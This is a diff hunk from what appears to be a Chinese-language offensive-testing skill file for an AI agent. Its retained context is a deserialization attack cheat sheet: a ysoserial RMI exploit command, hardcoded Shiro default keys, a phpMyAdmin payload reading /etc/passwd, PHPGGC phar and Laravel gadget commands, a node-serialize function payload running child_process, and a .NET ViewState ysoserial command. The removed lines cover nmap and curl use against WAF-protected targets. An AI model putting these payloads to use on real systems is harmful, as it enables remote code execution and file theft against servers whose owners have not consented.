@@ -78,10 +78,7 @@ EL/OGNL 探针区分：`%{7*7}`=49→OGNL；`${7*7}`=49 且 `%{7*7}` 原样→Sp
 **多语言反序列化补全**：ysoserial 链清单（CC1-7/Spring1-2/Jdk7u21 无依赖/URLDNS）；RMI 一键 `ysoserial.exploit.RMIRegistryExploit TARGET 1099 CommonsCollections1 "id"`（≤8u111）；Shiro 四枚 key：`kPH+bIxk5D2deZiIxcaaaA==`、`wGJlpLanyXlVB1LUUWolBg==`、`4AvVhmFLUs0KTA3Kprsdag==`、`Z3VucwAAAAAAAAAAAAAAAA==` + SHIRO-721 padding oracle；phpMyAdmin 反序列化读文件 `O:10:"PMA_Config":1:{s:6:"source";s:11:"/etc/passwd";}`；PHPGGC：`phpggc -l`、Laravel/RCE1-10、phar 生成 `phpggc -p phar -o x.phar Monolog/RCE1 system id`，phar 触发函数清单（file_exists/fopen/is_file/getimagesize 等）+ phar-jpg polyglot；Python pickle `__reduce__` 模板 + RestrictedUnpickler 白名单过宽判据（safe_builtins 含 eval/exec 即仍可利用）；PHP create_function 组合（private 属性 `\0类名\0` 前缀）。**Ruby**（整语言）：Marshal `\x04\x08` 指纹；YAML.load Gem 链（`loaded_from: "|id"`）；Gem::Installer→Net::WriteAdapter→`git_set: id`；工具 elttam/ruby-deserialization。**Node.js**（整语言）：node-serialize `{"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('id')}()"}`（尾部 IIFE）；funcster→constructor.constructor→process.mainModule.require。**.NET payload 级**：指纹 `AAEAAAD/////`（BinaryFormatter）；`ysoserial.exe -p ViewState -g TextFormattingRunProperties -c "cmd" --validationalg=SHA1 --validationkey=KNOWN_KEY`；JSON.NET `$type` ObjectDataProvider；Blacklist3r。
 ## v4.8 M6 工具通道兼容性声明
 
-> 口径（loop-core v4.8 纪律 3）：先 probe 后 batch——每个外部工具对目标首次使用前先用小样本探针确认可用性，探针被拦/挂起先切适配通道再批量；探针结果写入交付物工具声明小节。各工具在「挑战型 WAF / 封闭站」下的可用性与适配通道：
-
-- nmap：传输层扫描与应用层挑战无关——挑战型 WAF 下可用；封闭站/网关白名单外端口可能全 filtered——先 probe（top100 快扫）确认端口可达性再批量，必要时 --max-rate 限速防封锁。
-- curl：低频手工请求始终可用——也是挑战态复放的最小工具（channel-snapshot 快照 cookie/UA 复放）；禁用它做大批量枚举。
+> 通用工具通道、挑战态假阴性与适配方式统一见 `load_skill tool-channels`；本技能只保留专属差异。
 
 ## v5.6.0 证据分层与版本适用性（三凭证审计补强）
 
